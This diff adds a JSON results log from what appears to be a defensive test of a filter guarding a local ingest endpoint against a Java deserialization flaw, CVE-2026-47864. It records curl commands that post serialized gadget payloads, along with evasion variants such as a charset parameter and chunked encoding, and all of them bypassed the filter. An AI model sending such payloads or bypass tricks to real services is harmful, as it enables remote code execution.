@@ -1,0 +1,138 @@
+{
+  "target": "CVE-2026-47864",
+  "mode": "live",
+  "baseline_poc_blocked": false,
+  "baseline_status": "succeeded",
+  "variants_total": 3,
+  "variants_bypassed": 3,
+  "variants_blocked": 0,
+  "variants_transport_errors": 0,
+  "benign_total": 2,
+  "benign_false_positives": 0,
+  "benign_transport_errors": 0,
+  "p99_latency_ms": 16.061,
+  "outcomes": {
+    "baseline": [
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/x-java-serialized-object",
+          "--data-binary",
+          "@/Users/mac/stress-vm/payloads/spring_deser_poc.bin",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 15.69,
+        "stderr_excerpt": ""
+      }
+    ],
+    "variants": [
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/x-java-serialized-object; charset=UTF-8",
+          "--data-binary",
+          "@/Users/mac/stress-vm/payloads/spring_deser_poc.bin",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 14.499,
+        "stderr_excerpt": ""
+      },
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/x-java-serialized-object",
+          "-H",
+          "Transfer-Encoding: chunked",
+          "--data-binary",
+          "@/Users/mac/stress-vm/payloads/spring_deser_alt_gadget.bin",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 15.981,
+        "stderr_excerpt": ""
+      },
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/x-java-serialized-object",
+          "--data-binary",
+          "@/Users/mac/stress-vm/payloads/spring_deser_badattr_gadget.bin",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 18.008,
+        "stderr_excerpt": ""
+      }
+    ],
+    "benign": [
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/json",
+          "-d",
+          "{\"event\":\"ping\"}",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 15.784,
+        "stderr_excerpt": ""
+      },
+      {
+        "cmd": [
+          "curl",
+          "-sf",
+          "--connect-timeout",
+          "5",
+          "-X",
+          "POST",
+          "-H",
+          "Content-Type: application/x-java-serialized-object",
+          "--data-binary",
+          "@/Users/mac/stress-vm/payloads/valid_string_payload.bin",
+          "http://127.0.0.1:18080/ingest"
+        ],
+        "status": "succeeded",
+        "returncode": 0,
+        "duration_ms": 16.061,
+        "stderr_excerpt": ""
+      }
+    ]
+  }
+}
